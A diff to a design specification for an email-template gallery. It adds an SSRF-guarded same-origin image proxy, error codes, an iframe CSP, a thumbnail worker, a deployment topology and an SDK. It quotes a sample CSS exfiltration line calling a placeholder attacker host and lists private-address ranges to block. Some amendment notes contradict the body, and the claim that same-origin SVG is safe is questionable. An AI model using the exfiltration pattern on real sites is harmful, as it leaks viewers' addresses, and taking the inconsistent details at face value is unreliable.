@@ -433,6 +433,7 @@ state behind triggers that are hard to reason about across the ingest + patch pa
 | GET | `/api/v1/templates/{slug}/versions` | none | Version history (metadata only) | `200` |
 | GET | `/api/v1/templates/{slug}/versions/{version}` | none | One specific version incl. full HTML | `200` |
 | PATCH | `/api/v1/templates/{slug}` | admin session | Metadata/status only (no HTML) | `200` |
+| GET | `/api/v1/preview/image?u=<url>` | none | Proxied fetch of a remote image (SSRF-guarded, content-addressed cache; §8.3) | `200` image bytes; guarded failures return the §6.2 error envelope (`400`/`403`/`502`/`504`/`413`/`415`) |
 | GET | `/api/v1/health` | none | Readiness: DB + object storage ping | `200` / `503` |
 | GET | `/api/v1/health/live` | none | Liveness: process up, no dependency checks | `200` |
 
@@ -471,19 +472,21 @@ field of the structured log line.
 
 | Code | HTTP | Meaning |
 |---|---|---|
-| `invalid_request` | 400 | Body failed JSON Schema validation, or a field is malformed (slug, variables) |
+| `invalid_request` | 400 | Body failed JSON Schema validation, or a field is malformed (slug, variables); or the proxy `u` param is missing/malformed or a disallowed scheme (§8.3) |
 | `missing_idempotency_key` | 400 | `Idempotency-Key` header absent or not a UUID on `POST` |
 | `unauthenticated` | 401 | Missing or unknown API key (or missing admin session for `PATCH`) |
 | `invalid_api_key` | 401 | Key is present but revoked |
-| `forbidden` | 403 | Key lacks the required scope |
+| `forbidden` | 403 | Key lacks the required scope, or the image proxy refused a private/reserved address (§8.3) |
 | `not_found` | 404 | Slug or version does not exist |
 | `method_not_allowed` | 405 | Wrong HTTP method for a known path |
 | `conflict` | 409 | Slug race: two agents create the same slug with different first content in the same window |
-| `payload_too_large` | 413 | Body or field exceeds a size cap (§9) |
-| `unsupported_media_type` | 415 | `Content-Type` is not `application/json` on `POST`/`PATCH` |
+| `payload_too_large` | 413 | Body or field exceeds a size cap (§9), or the proxied image exceeds 5 MB (§8.3) |
+| `unsupported_media_type` | 415 | `Content-Type` is not `application/json` on `POST`/`PATCH`, or the proxy response is not `image/*` (§8.3) |
 | `rate_limited` | 429 | Rate limit exceeded (see 6.7) |
 | `internal` | 500 | Unhandled server error (message is generic; details go to logs) |
+| `bad_gateway` | 502 | Upstream image fetch failed: hostname did not resolve, more than one redirect, or the fetch otherwise failed (§8.3) |
 | `service_unavailable` | 503 | DB or object storage dependency down (health + read/write) |
+| `gateway_timeout` | 504 | Upstream image fetch exceeded the 3 s connect / 5 s total budget (§8.3) |
 
 ### 6.4 Pagination semantics (list endpoints)
 
@@ -791,6 +794,10 @@ with `{"status":"ok"}` while the process is up, regardless of dependencies.
   rows, and remain the mechanism for `/versions` (unchanged); §6.4.
 - §6.7 examples updated to the new envelope. The `source_agent` filter activates the §5.2
   `idx_email_template_source_agent` index (previously marked "reserved").
+- §6.1/§6.3 updated for the §8.3 image proxy: the proxy endpoint now returns the §6.2 error envelope
+  on guard failure (not a `200` placeholder), and `bad_gateway` (502) / `gateway_timeout` (504) joined
+  the error-code table; `invalid_request`, `forbidden`, `payload_too_large`, and
+  `unsupported_media_type` now also document their proxy uses.
 - No §15 Open Questions are settled by this amendment.
 
 ---
@@ -915,14 +922,15 @@ identical either way). Library: `sanitize-html@2.x` with an explicit allowlist.
 | `on*` event attributes (`onclick`, `onload`, …) | **Strip** (all of them) |
 | `href`/`src` with `javascript:`, `vbscript:`, `data:text/html`, `data:image/svg+xml` | **Strip the attribute** |
 | `<style>` blocks and `style=` attributes | **Keep** (email HTML depends on inline styles), but rewrite `url(...)` and `@import` (below) |
-| `<img src>` | **Keep**, but rewrite `src` to the proxied CDN URL (§8.3) |
+| `<img src>` | **Keep**, but rewrite `src` to the proxy endpoint URL (§8.3) |
 | Structural tags: `table`, `tr`, `td`, `div`, `p`, `h1`–`h6`, `span`, `a`, `img`, `ul/ol/li`, `hr`, `br`, `strong`, `em`, `u`, `s` | **Allow** |
 | All other tags and attributes | **Strip** (default-deny) |
 
-CSS hardening: every `url(...)` reference and `@import` inside kept `<style>`/`style=` is resolved
-through the image proxy at ingest (same rules as `<img>`); unresolvable or disallowed URLs are
-replaced with `none`. This kills CSS-based IP exfiltration (`background: url(https://attacker/log?ip=…)`)
-and `@import` SSRF without breaking table/inline-styled email layouts.
+CSS hardening: every `url(...)` reference and `@import` inside kept `<style>`/`style=` is rewritten at
+ingest to the proxy endpoint URL (§8.3) — the proxy fetches the target live at preview time, never at
+ingest — and unresolvable or disallowed URLs are replaced with `none`. This kills CSS-based IP
+exfiltration (`background: url(https://attacker/log?ip=…)`) and `@import` SSRF without breaking
+table/inline-styled email layouts.
 
 ### 8.2 Sandboxed preview
 
@@ -942,26 +950,73 @@ The detail page renders the template inside:
   popups, and — critically — **no `allow-same-origin`**, so the `srcdoc` document gets a unique
   *opaque origin*. It cannot read cookies, `localStorage`, or the app's DOM.
 - `srcdoc` (not a URL) means the iframe never issues a network navigation; the only subresources it
-  can load are the proxied `img`/CSS URLs already rewritten to the CDN.
+  can load are the proxied `img`/CSS URLs already rewritten to the proxy endpoint (§8.3).
 - `referrerpolicy="no-referrer"` prevents leaking the app URL to any third party.
 - The sanitized document also carries an injected CSP meta tag as defense-in-depth:
-  `<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; img-src https://cdn.example.com data:; font-src https://cdn.example.com; base-uri 'none'; form-action 'none'">`.
+  `<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; img-src 'self' data:; base-uri 'none'; form-action 'none'">`.
+  `img-src 'self'` matches the same-origin proxy path (`/api/v1/preview/image`) that every remote
+  image is rewritten to, so proxied images render inside the `sandbox=""` srcdoc iframe
+  (browser-verified); no third-party origin appears in the policy.
 
 App-origin CSP (delivered on the SPA's HTML): `default-src 'self'; script-src 'self'; style-src 'self'; img-src 'self' https://cdn.example.com data:; frame-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none';`.
 
 ### 8.3 Image proxy (SSRF/leakage control)
 
-- At ingest, the sanitizer collects every `img src` and CSS `url(...)`.
-- Each is fetched **server-side, once**, by the worker (not the browser), then re-encoded to WebP
-  and stored under an immutable content-hash key (§9). The rewritten `src` points at
-  `https://cdn.example.com/assets/{sha256}/{sha256}.webp`.
-- The proxy fetch enforces: `http`/`https` only; hostname resolved and the resolved IP **rejected if
-  private/link-local/loopback/reserved** (10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 169.254.0.0/16,
-  127.0.0.0/8, ::1, fc00::/7); max 3 redirects (each re-checked); 5 s timeout; max 5 MB download;
-  magic-byte sniff must match an allowed image MIME (`image/png|jpeg|gif|webp`). SVG is rejected and
-  rasterized only if explicitly allowed later (default: reject).
-- Result: the viewer's browser **never** contacts an agent-chosen host — no tracking pixels, no
-  third-party cookie, no SSRF from the browser's privileged position.
+Remote images are never fetched by the viewer's browser. The sanitizer rewrites every remote
+`img src` (and CSS `url(...)`) to the proxy endpoint on our own origin; the proxy performs the one
+and only server-side fetch of an agent-chosen URL, guarded end to end (ADR 0004 D1).
+
+**Endpoint.** `GET /api/v1/preview/image?u=<url>` — public (no auth), same as other reads. `u` is the
+URL-encoded original image URL.
+
+**Guard list (default-deny, applied in order, re-applied after every redirect):**
+
+1. **Scheme allowlist** — `https` only; `http` is permitted only when `ALLOW_INSECURE_PROXY=true`
+   (local dev), never in production.
+2. **DNS resolve, then refuse private/reserved ranges** — resolve the hostname first and refuse any
+   resolved address in loopback (`127.0.0.0/8`, `::1`), RFC1918 (`10.0.0.0/8`, `172.16.0.0/12`,
+   `192.168.0.0/16`), CGNAT `100.64.0.0/10`, link-local (`169.254.0.0/16`, `fe80::/10`),
+   unique-local (`fc00::/7`), `0.0.0.0/8`, multicast/reserved/broadcast (`224.0.0.0/4` and above), and
+   the cloud metadata endpoint `169.254.169.254`. IPv4 addresses carried inside IPv6 are judged by the
+   embedded IPv4 address: IPv4-mapped `::ffff:a.b.c.d`, deprecated IPv4-compatible `::a.b.c.d`, and
+   NAT64 `64:ff9b::/96`. The check runs against every address the name resolves to, not just the first.
+3. **Redirect policy** — at most **one hop**, and each hop is re-validated (scheme + resolved IP)
+   before it is followed. Redirects are not followed blindly.
+4. **Timeouts** — connect timeout **3 s**, total request budget **5 s**.
+5. **Size cap** — response body **5 MB**; the connection is aborted past the cap.
+6. **Content type** — the response `Content-Type` must match **`image/*`**; anything else is refused.
+
+**Cache.** Fetched bytes are hashed and stored content-addressed: cache key = `sha256(fetched bytes)`
+→ `assets/{sha256}` (§9.1). The key is **never derived from the URL** — identical bytes dedupe across
+templates and URLs, and no agent-supplied string ever becomes a path component. A short in-memory
+`u → sha256` memo (TTL 5 min, per process) lets a repeat request serve from storage without
+re-fetching; the stored object itself is immutable.
+
+**Failure behaviour.** Guard refusals return the standard §6.2 error envelope — never a `200`
+placeholder — with a distinct code per failure class, all logged server-side (rate-limited) for
+diagnostics:
+
+- `400 invalid_request` — `u` missing/malformed, non-`http(s)` scheme, embedded credentials, or no host (guards 1–2).
+- `403 forbidden` — any resolved address (or IP literal) is private/reserved (guard 3).
+- `502 bad_gateway` — hostname did not resolve, more than one redirect, a redirect without/invalid `Location`, or the fetch otherwise failed (guard 4).
+- `504 gateway_timeout` — the 3 s connect or 5 s total budget elapsed (guard 5).
+- `413 payload_too_large` — body exceeds 5 MB (guard 6).
+- `415 unsupported_media_type` — response `Content-Type` is not `image/*` (guard 7).
+
+The proxy never emits an HTML error page — the response is always JSON, so nothing about the failure
+is reflected into the iframe document, and the preview `<img>` renders an empty slot rather than the
+remote bytes.
+
+**Response headers.**
+
+- `Content-Type`: the fetched image's `Content-Type` (served as-is; the proxy never re-encodes).
+- `Cache-Control: public, max-age=86400, immutable` (bytes are content-addressed and immutable).
+- `X-Content-Type-Options: nosniff`.
+- **No `Set-Cookie`** — the proxy forwards no request cookies and sets none; the browser's cookie jar
+  is never touched by the proxied fetch.
+
+Result: the viewer's browser only ever contacts our own origin — no tracking pixels, no third-party
+cookie, no SSRF from the browser's privileged position.
 
 ### 8.4 Origin decision
 
@@ -977,6 +1032,23 @@ The "raw HTML" tab shows `html` verbatim via `<textarea readonly>` or a highligh
 *text*, never parsed as a document, so it cannot execute. Export (§6) serves the same verbatim bytes
 as a `.html` download; the file is explicitly a download attachment, not rendered by the gallery.
 
+### Amendment log
+
+- §8.3 replaced the Phase-1 ingest-time WebP proxy with the ADR 0004 D1 **live** proxy contract
+  (`GET /api/v1/preview/image?u=<url>`, scheme/IP/redirect guards, 3 s/5 s timeouts, 5 MB cap,
+  `image/*` only, sha256 cache key, placeholder-on-failure, header set).
+- §8.1/§8.2 updated to match: `<img src>`/CSS `url(...)` now rewrite to the proxy endpoint on our own
+  origin (fetched live at preview time, not at ingest), and the iframe CSP `img-src`/`font-src` point
+  at `gallery.example.com` instead of `cdn.example.com`.
+- §8.3 reconciled with the shipped proxy: guard refusals now return the §6.2 error envelope with
+  distinct codes (`400 invalid_request`, `403 forbidden`, `502 bad_gateway`, `504 gateway_timeout`,
+  `413 payload_too_large`, `415 unsupported_media_type`) instead of `200` + 1×1 placeholder;
+  `Cache-Control` corrected to `public, max-age=86400, immutable`; guard list completed with
+  `fe80::/10` (IPv6 link-local), `100.64.0.0/10` (CGNAT), multicast/reserved/broadcast, and the
+  IPv4-mapped / IPv4-compatible / NAT64 IPv6 encodings.
+- §8.2 iframe CSP corrected to the shipped `img-src 'self' data:` (the proxy path is same-origin, so
+  `'self'` matches inside the `sandbox=""` srcdoc iframe) and the obsolete `font-src` directive removed.
+
 ---
 
 ## 9. Storage & Thumbnails
@@ -989,7 +1061,7 @@ server-owned identifiers — **never** from user/agent-supplied strings (no path
 | Kind | Key | Content-Type |
 |---|---|---|
 | Thumbnail | `templates/{template_id}/versions/{version}/thumbnail.webp` | `image/webp` |
-| Proxied inline image | `assets/{sha256}/{sha256}.webp` | `image/webp` |
+| Proxied inline image | `assets/{sha256}` | original fetched `Content-Type` (e.g. `image/png`) |
 
 - `{template_id}` = version row's `template_id` UUID, `{version}` = integer version number.
 - `{sha256}` = hex SHA-256 of the downloaded image bytes (content-addressed → immutable, dedupes
@@ -1008,22 +1080,46 @@ server-owned identifiers — **never** from user/agent-supplied strings (no path
 | `slug` | 64 chars |
 | `tags` | ≤ 20 tags, ≤ 40 chars each |
 | `variables` | ≤ 50 entries |
-| Proxied image download | ≤ 5 MB per image, re-encoded to ≤ 300 KB WebP |
+| Proxied image download | ≤ 5 MB per image, served as fetched (no re-encode; cap enforced by the proxy, §8.3) |
 | Thumbnail output | ≤ 200 KB WebP (quality dialed down to fit) |
 
-### 9.3 Thumbnail production
+### 9.3 Thumbnail production (worker-only, D3)
 
-1. Worker claims a `pending` `thumbnail_job` (see §4.3) and loads the version's `preview_html`.
-2. Renders in headless Chromium (Playwright): viewport `1200px` wide, device scale factor `0.5`
-   (keeps bytes small), scripts disabled (`javaScriptEnabled: false`), network requests to
-   non-CDN hosts blocked (only the proxied `cdn.example.com` images load), full-page height capped
-   at `2000px`.
-3. Captures a screenshot of the top `1200×2000` region, encodes **WebP quality 80**, and `PUT`s to
-   the thumbnail key.
-4. On success, `UPDATE template_version SET thumbnail_url = '<cdn url>'` and marks the job `done`.
-5. **On failure** (crash, timeout, empty render): retry up to **3 attempts** with exponential
-   backoff (2s, 4s, 8s). If all fail, mark the job `failed` and leave `thumbnail_url` **NULL**. The
-   gallery UI shows a neutral placeholder for NULL thumbnails; ingest and browsing are unaffected.
+Thumbnails are computed **only** in the worker process, never in the API. The pipeline is gated by
+`THUMBNAILS` (default `off` locally); when off, every code path degrades to the monogram placeholder.
+
+1. **Claim.** The worker polls `thumbnail_job` and claims pending rows atomically via
+   `SELECT … WHERE status='pending' ORDER BY created_at FOR UPDATE SKIP LOCKED LIMIT $N`, setting
+   `status='running'` and `claimed_at=now()`. Bounded concurrency (default 2 renders in parallel).
+2. **Render.** Load the version's sanitized `preview_html` and render it in headless Chromium
+   (Playwright) at a **1200×900** viewport, scripts disabled (`javaScriptEnabled: false`), network
+   requests to non-own-origin hosts blocked.
+3. **Encode.** Encode **WebP** (quality 80), targeting ≤ 200 KB (quality dialed down to fit).
+4. **Store.** `PUT` the bytes to the thumbnail key
+   `templates/{template_id}/versions/{version}/thumbnail.webp` (§9.1).
+5. **Update + delete.** `UPDATE template_version SET thumbnail_url = '<cdn url>'`; if this version is
+   the template's `current_version_id`, also set `email_template.thumbnail_state = 'ready'`; then
+   **DELETE the job row** (a successful job leaves the outbox, keeping it bounded).
+6. **Failure path.** On crash, timeout, empty render, or storage error: increment `attempts` and retry
+   up to **3 attempts** with backoff (2 s, 4 s, 8 s). If all fail, mark the job `failed` (kept for
+   diagnosis) and, when this is the current version, set `email_template.thumbnail_state = 'failed'`;
+   `thumbnail_url` stays `NULL`. The gallery shows the neutral placeholder.
+
+**Invariant: publish never waits on a thumbnail.** The outbox insert and the render are on opposite
+sides of the ingest commit (§7.2 step 9 vs. the post-commit worker poll), so a template publishes
+successfully with `thumbnail_url = null` — and with no job at all when `THUMBNAILS=off`.
+
+**Migration note** (additive, not a §5 rewrite): `email_template.thumbnail_state`
+`text NOT NULL DEFAULT 'pending'` (`pending | ready | failed`), applied by a forward migration before
+the worker ships; a new publish resets it to `pending`.
+
+### Amendment log
+
+- §9.3 rewritten as the ADR 0004 D3 worker-only pipeline (claim → render 1200×900 → WebP → store →
+  update version row → delete job), `THUMBNAILS` gate, 3-retry failure path marking
+  `email_template.thumbnail_state='failed'`, and the publish-never-waits invariant.
+- §9.1/§9.2 aligned: proxied images are stored at `assets/{sha256}` with their original
+  `Content-Type` (no re-encode), matching the live proxy in §8.3.
 
 ---
 
@@ -1092,31 +1188,52 @@ server-owned identifiers — **never** from user/agent-supplied strings (no path
 
 ## 11. Deployment & Scaling Path
 
-### 11.1 v1 topology (single VM + docker-compose)
+### 11.1 v1 topology (single VM + docker-compose, D5)
 
-One VM (e.g. 4 vCPU / 8 GB) runs five containers behind Caddy:
+One VM (4 vCPU / 8 GB) runs **six** Compose services behind Caddy (ADR 0004 D5):
 
-```
-[ Internet ] → Caddy (:443, TLS) ── /api/* ──→ api (Fastify, 1 instance)
-                                  └─ /static/* → CDN (static assets + thumbnails)
-        api ──→ postgres (Postgres 16)
-        worker (Playwright) ──→ postgres (outbox) ──→ minio/R2 (thumbnails)
-        minio (dev) or R2 (prod) ← worker writes, CDN reads
-```
+| Service | Role | State | Ports (host) | Healthcheck |
+|---|---|---|---|---|
+| `caddy` | TLS termination; reverse proxy (`/api/*` → `api`, `/` → `web`) | stateless | `443`, `80` | HTTP 200 on a probe route |
+| `api` | Fastify JSON API | stateless | — (internal) | `GET /api/v1/health` → `200` |
+| `worker` | Thumbnail renderer (Playwright + Chromium) | stateless (state lives in the Postgres outbox) | — (internal) | process-liveness probe |
+| `web` | Static React SPA build (static server) | stateless | — (internal) | HTTP 200 on `/` |
+| `postgres` | PostgreSQL 16 — data, outbox, FTS | **stateful** (volume `pgdata`) | `5432` (dev only) | `pg_isready` |
+| `minio` | S3-compatible object storage (dev) | **stateful** (volume `miniodata`) | `9000`/`9001` (dev only) | `/minio/health/live` |
 
-`docker-compose.yml` services: `caddy`, `api`, `worker`, `postgres`, `minio`. Named volumes:
-`pgdata` (Postgres), `miniodata` (MinIO). The API and worker share the same image (different
-entrypoint), which keeps the build single-command.
+- **Stateless**: `caddy`, `api`, `worker`, `web` — no named volumes; any instance is replaceable.
+- **Stateful**: `postgres` (`pgdata`), `minio` (`miniodata`) — the only two things whose loss is a
+  data-loss event. Both are backed up (§12.4).
+- `api` and `worker` share one image (different entrypoints); the worker image is the only place
+  Chromium exists. `web` is a static-asset image built by CI.
+
+**Boot & migration.** `api` runs migrations at startup before serving:
+`node-pg-migrate up && node dist/server.js`. Readiness stays `503` until migrations pass and the
+health check is green, so Caddy never routes traffic to a half-migrated instance. (The old manual
+`docker compose run --rm api node-pg-migrate up` step is replaced by this entrypoint.)
 
 First-deploy recipe:
 
 1. Provision the VM; DNS `gallery.example.com` → VM IP.
 2. Copy `sops`-decrypted `.env` (DB password, `ADMIN_*`, MinIO keys) to the host.
 3. `docker compose up -d postgres minio caddy` → wait healthy.
-4. `docker compose run --rm api node-pg-migrate up` (migrations).
-5. `docker compose up -d api worker`.
-6. `curl -f https://gallery.example.com/api/v1/health` → expect `200`; then create the first API
-   key via the admin CLI/UI and run the §13 curl smoke test.
+4. `docker compose up -d api worker web` (api self-migrates at boot).
+5. `curl -f https://gallery.example.com/api/v1/health` → `200`; create the first API key and run the
+   §13 smoke test.
+
+**Backups.** Postgres nightly `pg_dump` + WAL archiving for PITR (§12.4); MinIO bucket versioning. In
+production both are replaced by managed services (below).
+
+**Managed-Postgres / R2 swap.** `postgres` and `minio` are containers only for v1 dev/self-host. For
+production, drop those two services (and their volumes) and point the app at managed services — a
+code-free, config-only swap:
+
+- `postgres` → managed Postgres: set `DATABASE_URL`, remove the `postgres` service + `pgdata` volume;
+  PITR becomes the provider's job.
+- `minio` → Cloudflare R2: set `STORAGE_DRIVER=s3` plus `S3_ENDPOINT`/`S3_*` credentials, remove the
+  `minio` service + `miniodata` volume; bucket versioning + replication become the provider's job.
+
+`caddy`, `api`, `worker`, and `web` are unchanged — only environment variables differ.
 
 ### 11.2 Ordered scaling path
 
@@ -1152,6 +1269,12 @@ First-deploy recipe:
 - **Egress** is the hidden killer for image-heavy galleries — mitigated by R2 (zero egress) + CDN
   caching of immutable, content-addressed assets.
 - **Object storage** cost is proportional to thumbnail + proxied-image bytes, both capped (§9.2).
+
+### Amendment log
+
+- §11.1 rewritten to the ADR 0004 D5 six-service Compose topology (`caddy`, `api`, `worker`, `web`,
+  `postgres`, `minio`), with the stateless/stateful split, ports, healthchecks, migration-at-boot, and
+  the managed-Postgres/R2 swap notes.
 
 ---
 
@@ -1305,6 +1428,87 @@ Re-sending the *identical* request (same `Idempotency-Key`) returns `200` with t
    the publish returns. `thumbnail_url` will be `null` at first and populate asynchronously — poll
    `GET /api/v1/templates/{slug}` if you need it.
 
+### 13.4 Producer SDK & CLI (D4)
+
+A TypeScript package, **`@template-gallery/producer`**, turns a publish into a one-liner. Two entry
+points:
+
+- **`publish()`** — programmatic API:
+  `publish({ file, slug, name, agent, subject?, category?, tags?, status?, dryRun?, apiKey?, baseUrl? })`.
+- **`template-gallery`** — CLI binary (the package `bin`), for agent scripts and `npx`.
+
+**Deterministic `Idempotency-Key` (D4).** The SDK never asks for a key. It computes
+`Idempotency-Key = hex(sha256(html + "\n" + subject))` — byte-for-byte the server's `content_hash`
+input (§7.3) — and sends that as the header. A network retry resends the same key and is replayed;
+an intentional edit produces a new hash, hence a new version. No random UUID that would turn a
+dropped response into a duplicate. (An operator-forced republish of unchanged content uses an
+explicit `--new-idempotency` flag, which the SDK maps to a fresh random key.)
+
+> Reconciliation note: this supersedes the Phase-1 "UUID v4" wording for the key in §6.3/§7.2 — the
+> server's `Idempotency-Key` validation now accepts the 64-hex content hash in addition to a UUID v4.
+> The hash byte order is `html`, then `\n`, then `subject` (matching §7.3); ADR 0004 D4's prose wrote
+> `subject + "\n" + html`, but its binding definition is "the server's `content_hash` input", so the
+> §7.3 order wins.
+
+**Retry policy.** 3 attempts, backoff **250 ms → 1 s → 4 s**; retry only on `429`, any `5xx`, or a
+network error — never on `4xx` (a validation/auth error cannot be fixed by retrying). Because the key
+is deterministic, retries are safe by construction.
+
+**CLI surface** (`template-gallery publish`):
+
+| Flag | Required | Meaning |
+|---|---|---|
+| `--file` | yes | Path to the template HTML. |
+| `--slug` | yes | Stable slug, reused across versions (§13.3 rule 2). |
+| `--name` | yes | Display name. |
+| `--agent` | yes | `source_agent` identity; selects the `X-Api-Key` to send. |
+| `--subject` | no | Subject line; when omitted the SDK extracts `<title>` from the HTML, else falls back to `--name`. |
+| `--category` | no | Free-text category (single value). |
+| `--tag` | no | Repeatable; each occurrence adds one tag. |
+| `--status` | no | Desired status. In v1 every first publish is `draft` (§7.2 step 6), so the flag is forwarded only for keys with admin/curation scope and ignored otherwise. |
+| `--dry-run` | no | Validate and print the request (and the derived key) without sending. |
+
+**Worked example** (copy this):
+
+```bash
+# one-time: export the API key
+export TEMPLATE_GALLERY_API_KEY="***"
+
+# publish — derives the idempotency key from content; safe to re-run on a flaky network
+npx template-gallery publish \
+  --file out.html \
+  --slug welcome-email \
+  --name "Welcome Email" \
+  --agent lifecycle-bot \
+  --subject "Welcome to {{product}}!" \
+  --category welcome \
+  --tag onboarding \
+  --tag signup
+
+# re-running the identical command returns the same template/version (replayed), not a duplicate
+```
+
+Programmatic equivalent:
+
+```ts
+import { publish } from '@template-gallery/producer';
+await publish({
+  file: 'out.html', slug: 'welcome-email', name: 'Welcome Email',
+  agent: 'lifecycle-bot', subject: 'Welcome to {{product}}!',
+  category: 'welcome', tags: ['onboarding', 'signup'],
+  apiKey: ***,
+});
+```
+
+The SDK reads `TEMPLATE_GALLERY_API_KEY` and `TEMPLATE_GALLERY_URL` (default
+`https://gallery.example.com/api/v1`) from the environment; `--dry-run` prints the exact request it
+would send.
+
+### Amendment log
+
+- Added §13.4 Producer SDK & CLI (`@template-gallery/producer`): `publish()` + `template-gallery`
+  binary, deterministic D4 `Idempotency-Key`, retry policy, CLI flag table, and a worked example.
+
 ---
 
 ## 14. Risks
@@ -1325,30 +1529,46 @@ Re-sending the *identical* request (same `Idempotency-Key`) returns `200` with t
 
 ## 15. Open Questions
 
-Addressed to the Orchestrator; each carries a recommended default so work proceeds without a
-blocking answer.
+Phase 3 (ADR 0004 D1–D5) settled several formerly-open items. The list below is pruned to what is
+genuinely undecided; each still carries a recommended default so work proceeds without a blocking
+answer.
 
-1. **Hosting provider for production v1** — managed Postgres + R2 on a specific cloud (Fly.io,
-   Render, Railway, or AWS)? *Recommended default:* Render (managed Postgres + Docker services) or
-   Fly.io for the app + worker, Cloudflare R2 for storage; the docker-compose topology is
-   provider-agnostic so this decision can land later without design change.
-2. **Admin authentication method in v1** — email/password with argon2id (as specced) or an external
-   IdP (Google/GitHub OIDC) from day one? *Recommended default:* email/password for v1; the session
-   model already isolates the swap to OIDC.
-3. **Public vs. private gallery** — are read endpoints truly unauthenticated, or should the whole
-   gallery sit behind the admin login even in v1? *Recommended default:* public read (matches the
-   brief's "read-only library" and "future collaborator"); auth-gated read is a one-flag change
-   later.
-4. **Default `status` for a first publish** — `draft` (specced) or auto-`active`? *Recommended
-   default:* `draft`; the operator explicitly activates after review, which matches the "approve or
-   archive" flow.
-5. **`category` as free text vs. a curated enum** — the brief lists examples (`welcome`,
-   `onboarding`, `receipt`, `winback`) but does not fix the set. *Recommended default:* free text
-   with a partial index (specced); a managed category list can be layered on without a schema
-   change.
-6. **Image proxy SVG policy** — reject SVG outright (specced) or rasterize it to WebP at ingest?
-   *Recommended default:* reject SVG in v1 (smallest attack surface); rasterize later if email
-   templates need vector assets.
-7. **Webhook/event emission** — the brief marks it "optional, designed for but not required in v1".
-   *Recommended default:* ship v1 without webhooks; the `ingest_event` table is the de-facto event
-   log a future webhook worker can replay from.
+### Settled by Phase 3
+
+- **Image proxy SVG policy** (D1) — closed: the `image/*` allowlist includes `image/svg+xml`, served
+  as-is with `X-Content-Type-Options: nosniff`; no rasterization (the proxy never re-encodes, §8.3).
+  SVG is safe here because an `<img>`-context SVG cannot execute script. The old "reject SVG" default
+  is dropped.
+- **Default `status` on first publish** — closed: `draft`, already implemented (§7.2 step 6). The SDK
+  `--status` flag (§13.4) overrides it only for keys with curation scope.
+- **Webhook / event emission** — closed: v1 ships without webhooks; `ingest_event` is the replayable
+  event log a future webhook worker can consume.
+- **Deployment topology** (D5) — closed: single VM + Docker Compose + Caddy, six services, no
+  Kubernetes (§11.1). Only the *provider* remains open (below).
+
+### Still open (genuine blocker)
+
+1. **Production hosting provider** — D5 settled the topology, not the vendor. Which VM host and which
+   managed Postgres run production? *Recommended default:* any single-VM host + Cloudflare R2; the
+   Compose file is provider-agnostic and the swap (§11.1) is config-only.
+
+The remaining Phase-1 questions are non-blocking — each already has an implemented default — and are
+retained here for completeness: admin auth = email/password (§10.6, OIDC-swappable), gallery = public
+read (§6), `category` = free text + partial index (§5.2).
+
+### Amendment log
+
+- Phase 3 closed four items (SVG policy, default status, webhooks, deploy topology) and narrowed the
+  hosting question to the provider only; §15.
+
+---
+
+## Phase 3 Change Summary
+
+- §6.1: added `GET /api/v1/preview/image?u=<url>` to the endpoint table.
+- §8.3: live proxy per ADR 0004 D1 (guards, sha256 cache key, TTL, placeholder-on-failure, headers); §8.1/§8.2 CSP aligned.
+- §9: worker-only thumbnail pipeline (claim → render 1200×900 → WebP → store → update → delete); `thumbnail_state` failure path via migration.
+- §11.1: six-service Compose topology (`caddy`, `api`, `worker`, `web`, `postgres`, `minio`), boot migration, backups, managed-Postgres/R2 swap.
+- §13.4: `@template-gallery/producer` (`publish()` + CLI), deterministic D4 `Idempotency-Key`, retry policy, worked example.
+- §15: closed four open items; hosting-provider choice is the sole genuine blocker.
+- §5 DDL, §6 endpoints (other than the proxy row), and §7 idempotency are unchanged.
